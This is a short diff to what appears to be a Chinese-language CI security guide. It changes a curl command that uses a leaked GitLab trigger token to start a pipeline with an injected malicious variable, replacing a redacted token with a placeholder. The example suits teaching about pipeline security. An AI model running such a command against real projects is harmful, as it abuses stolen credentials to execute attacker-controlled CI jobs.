@@ -288,7 +288,7 @@ test:
 
 # 利用泄露的 Trigger Token
 curl -X POST \
-  -F "token=<REDACTED>" \
+  -F "token=LEAKED_TRIGGER_TOKEN" \
   -F "ref=main" \
   -F "variables[MALICIOUS_VAR]=payload" \
   "https://gitlab.com/api/v4/projects/PROJECT_ID/trigger/pipeline"
